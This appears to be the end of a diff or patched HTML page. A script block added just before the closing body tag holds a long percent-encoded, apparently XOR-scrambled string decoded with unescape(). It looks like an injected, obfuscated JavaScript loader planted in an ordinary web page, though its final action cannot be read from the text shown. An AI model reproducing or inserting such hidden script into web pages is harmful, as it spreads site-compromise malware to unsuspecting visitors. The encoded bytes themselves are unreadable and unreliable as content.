%20%3a%09%0a%16%1d%1c%1f%7f%0d%0c%05%0f%17%1f%1a%1c%27%2c%1c%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%0a%01%1f%1a%1c%16%2c%2d%1f%30%2c%1a%58%42%45%43%41%52%16%51%56%1f%42%49%45%5b%46%23%1f%56%47%45%42%28%1f%40%41%48%16%4a%5c%40%56%1c%4a%42%50%40%1c%47%4d%5a%41%5c%41%1a%26%16%43%48%4e%45%0d%0c%16%19%17%1f%2b%2d%16%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%39%35%3a%34%3c%39%3f%35%3e%3f%3c%3f%3d%09%00%19%17%1f%1a%1c%16%1d%1c%65%77%6c%67%7a%6e%66%6d%1a%72%6d%6f%60%64%72%52%70%48%6e%68%72%65%24%7a%77%48%68%71%72%2d%16%7c%04%09%1a%1c%16%1d%1c%1f%61%6f%68%7b%75%17%60%67%70%61%77%67%53%76%1e%39%16%75%7d%4b%6d%71%7a%2f%66%68%68%72%61%78%21%6a%67%1a%3f%34%1d%23%62%64%2c%77%7a%66%7b%74%77%1c%72%79%1c%62%64%2c%77%7a%66%7b%74%77%2e%7a%6c%48%6e%75%65%74%4b%66%7a%64%22%2b%16%3e%3f%3c%1c%20%65%6b%75%60%75%61%22%21%38%0f%09%1c%1e%1a%16%19%17%62%6b%6e%7b%71%1c%67%63%73%47%69%75%6c%66%6b%72%61%66%71%1f%3f%1e%65%6b%75%60%75%61%50%7c%2f%71%6e%6f%65%22%6b%61%17%3c%38%1c%6b%65%2e%62%63%72%61%6f%68%79%78%1a%78%72%1d%61%67%2e%6b%65%7a%62%6e%6e%74%6b%21%38%0f%09%0f%08%1a%16%19%17%1f%1a%61%67%6f%70%64%6e%72%41%62%2b%60%6d%68%67%78%45%50%4c%48%1e%39%16%27%29%3a%09%0a%05%0b%1c%1f%1c%1e%1a%16%28%26%1f%56%63%65%6d%6b%6b%69%61%68%16%74%7c%61%29%69%69%71%67%66%6d%70%6d%16%61%68%6d%7d%63%16%6b%6b%6a%63%1e%4c%5b%48%45%1f%69%67%65%6a%68%68%69%69%1a%6c%6e%6c%6b%66%1c%6b%62%70%64%65%6f%74%71%0a%01%1f%1a%1c%16%1d%1c%68%66%1e%22%6e%66%7a%42%65%70%6d%64%6d%71%6b%65%77%21%19%72%0c%0c%1c%16%1d%1c%1f%1c%1e%1a%6b%68%65%72%76%1c%7b%76%62%42%63%72%77%16%3a%17%5a%24%51%6d%6e%77%60%22%2a%1a%24%2b%25%6d%61%75%16%50%67%73%24%61%67%7a%6e%7d%64%56%76%24%6e%63%6f%24%63%62%16%3a%35%1f%22%61%6e%2f%61%60%70%65%63%67%77%70%1f%7e%78%16%60%64%2d%69%61%76%6d%60%66%71%6d%1c%72%79%1c%21%77%6d%71%65%27%20%2d%76%72%61%6e%24%28%2b%29%59%33%0a%01%1f%1a%1c%16%1d%1c%1f%1c%63%6b%64%74%7b%1f%77%77%68%43%63%71%1c%3d%1a%6a%68%6a%74%69%67%64%71%2e%62%72%65%65%7a%62%4c%6b%61%6f%6d%6f%70%27%25%62%6d%7c%20%20%3a%09%0a%16%1d%1c%1f%1c%1e%1a%16%74%7c%61%44%63%78%2f%61%6b%63%73%77%44%66%64%64%1a%3f%16%24%70%75%2f%73%71%68%75%68%61%77%25%33%0e%0a%1f%1c%1e%1a%16%19%17%1f%77%77%68%40%63%73%71%2c%60%67%77%4c%60%67%64%2e%70%61%1f%3f%3c%1a%73%0a%01%1f%1a%1c%16%1d%1c%1f%1c%1e%1a%6b%68%65%72%76%1c%68%1d%3f%1f%60%6f%67%7d%6a%6c%6d%76%2e%6b%73%67%60%70%65%41%62%62%64%64%68%70%2e%24%62%74%70%72%6b%64%20%20%3a%09%0a%16%1d%1c%1f%1c%1e%1a%16%19%17%61%28%61%62%62%71%72%4e%61%69%6d%19%34%1f%23%70%7c%2e%71%74%62%72%65%68%2a%69%73%68%25%16%28%1c%27%71%63%28%7a%68%43%6e%73%67%78%40%63%72%67%26%2d%16%3a%34%3c%1a%71%6d%69%67%62%70%65%66%5a%73%5a%74%64%41%69%71%2e%73%6d%4a%6b%7f%62%79%42%65%71%6d%25%2b%1f%3d%1e%23%16%66%6a%73%6d%76%6d%24%1c%39%1c%27%23%21%3c%04%09%1a%1c%16%1d%1c%1f%1c%1e%1a%16%67%25%73%61%74%7a%40%6d%6d%70%65%68%7a%19%34%1f%77%61%33%0e%0a%1f%1c%1e%1a%16%19%17%1f%1a%1c%68%2f%6d%6d%61%6a%6d%6b%6c%17%3c%1a%24%21%1d%3f%3d%1c%7b%09%00%19%17%1f%1a%1c%16%1d%1c%1f%1c%1e%1a%7b%62%63%64%67%70%6d%61%50%75%51%75%64%4b%66%7b%1f%39%1c%7b%60%39%0c%0a%1e%1a%16%19%17%1f%1a%1c%16%1d%1c%1f%72%65%68%6a%62%79%53%70%42%61%62%71%60%24%72%70%42%6e%7a%73%2d%39%05%0b%1c%1f%1c%1e%1a%16%19%17%1f%1a%7f%33%0e%0a%1f%1c%1e%1a%16%19%17%1f%1a%1c%7b%76%62%41%63%70%28%69%69%67%64%68%60%4b%65%6b%6b%60%26%64%21%3c%04%09%1a%1c%16%1d%1c%1f%1c%1e%79%21%3c%04%09%1a%1c%16%1d%1c%1f%1c%1e%67%67%6b%7b%64%68%70%4d%69%2e%60%6c%6e%61%64%65%4a%67%6d%68%6a%25%71%74%62%40%65%78%2e%32%0c%0c%1c%16%1d%1c%1f%1c%7d%09%00%0a%01%1f%1a%1c%16%1d%1c%62%6d%6c%77%7a%19%6e%71%6d%60%16%3e%1c%63%6d%63%71%65%62%65%73%28%61%78%66%63%73%67%45%6e%6d%6a%6c%6d%76%24%2f%61%6b%75%25%29%3f%05%0f%17%1f%1a%1c%16%1d%65%71%6b%62%28%6b%6d%68%72%77%4e%69%6e%67%1f%3f%1e%23%6b%61%68%6d%68%67%62%2e%65%71%6b%62%23%33%0a%01%1f%1a%1c%16%1d%1c%62%6d%6c%77%7a%19%6d%68%6e%70%6d%73%67%63%50%74%1a%35%19%2f%20%62%63%7b%40%63%73%67%67%6b%78%6e%6c%72%1a%78%72%1d%71%64%68%65%67%7a%62%6b%53%70%51%7d%63%41%60%70%1e%39%35%3a%17%21%57%67%65%76%63%21%2b%0d%0c%16%19%17%1f%1a%1c%16%1d%3d%1f%63%63%76%61%73%6c%53%70%0f%00%1d%1c%1f%1c%1e%1a%16%19%31%1f%65%61%7a%6a%76%64%50%74%28%6c%6e%63%73%61%72%2e%60%64%1f%3f%3c%1a%2e%64%6f%2d%67%63%7a%66%65%6e%72%79%1a%72%7d%17%62%62%2e%63%62%70%64%65%6f%74%61%19%73%7b%1a%22%5d%6e%77%6c%22%29%28%7a%68%43%6e%73%67%78%40%63%72%67%26%2d%16%3a%34%3c%1a%71%6d%69%67%62%70%65%66%5a%73%5a%74%64%41%69%71%2e%73%6d%4a%6b%7f%62%79%42%65%71%6d%25%2b%28%39%0d%0c%05%0f%17%1f%1a%1c%16%1d%66%68%68%72%61%78%62%6b%53%70%2e%6c%6c%72%44%63%63%62%2e%21%6a%67%2e%1c%61%61%74%28%1c%3d%38%16%7c%04%09%1a%1c%16%1d%1c%1f%1c%1e%67%67%6b%7a%73%1a%77%78%69%51%73%72%1e%39%16%64%6f%2d%71%72%62%1d%78%7b%1c%63%62%24%6d%60%6d%6f%1c%72%79%1c%21%22%3b%09%00%19%17%1f%1a%1c%16%1d%1c%2e%2d%1e%4c%61%6c%68%1f%76%6b%6a%62%69%1f%63%62%65%16%63%60%64%6e%60%16%6f%63%6c%67%2f%68%69%6a%68%2b%1a%63%65%63%6b%6b%1c%6c%65%65%66%17%65%6d%68%6d%1d%60%60%72%69%1a%5d%57%43%1f%22%6f%61%70%63%6b%3a%1e%76%78%66%65%72%76%76%24%65%70%6c%68%1e%29%34%19%5b%51%45%4e%5b%51%56%28%0f%08%1a%16%19%17%1f%1a%1c%16%60%6d%6d%71%72%1a%7b%6d%7c%66%48%63%65%66%1c%3c%1c%75%74%62%54%7b%71%28%71%66%69%6b%73%24%27%2b%2f%2e%25%6f%6b%6c%2e%2a%2e%71%67%6e%6e%69%64%6c%27%2b%58%24%65%70%6c%68%2c%2c%27%6e%23%1f%23%25%21%2f%72%64%6c%6a%65%6b%62%2f%2e%5f%2f%57%5e%2d%66%28%1e%23%16%20%20%2d%76%6d%5d%6d%6c%64%72%43%65%7b%62%2f%28%3f%0f%00%1d%1c%1f%1c%1e%1a%16%19%6a%6e%68%71%7a%1d%60%68%71%6e%6e%69%7e%45%60%69%67%16%3e%1c%62%64%2c%68%69%6a%6c%1f%7e%78%16%60%64%2d%6e%61%69%69%19%73%7b%1a%71%62%76%65%4d%63%6d%61%16%7d%73%1f%5a%50%5c%1d%20%7a%6b%62%72%16%2c%17%30%79%5c%33%0e%0a%1f%1c%1e%1a%16%19%17%1f%67%6d%64%70%70%1f%69%65%7d%16%3a%17%21%76%76%57%23%1c%2a%1c%26%67%6e%2b%60%63%1a%78%72%1d%6b%63%74%29%3f%05%0f%04%09%1a%1c%16%1d%1c%1f%1c%1e%67%67%6b%7a%73%1a%61%69%73%60%1f%3f%1e%66%67%64%7c%6c%61%6e%7a%2f%61%71%67%61%76%6d%42%63%64%69%67%64%71%24%26%60%69%70%2f%2e%32%0c%0c%1c%16%1d%1c%1f%1c%1e%1a%6b%66%79%63%28%61%62%62%71%72%4e%61%69%6d%19%34%1f%23%70%7c%2e%61%60%72%62%23%16%2c%17%27%6f%67%71%1d%3f%3c%3f%1e%67%7d%77%79%64%68%70%46%69%63%78%6b%6c%63%43%62%70%1f%3b%1c%2f%1d%63%62%70%69%70%6d%20%17%399046077%33%39%32%33%30%33%31' + unescape('%27%29%29%3b'));
+// -->
+</script>
 </body>
 </html>
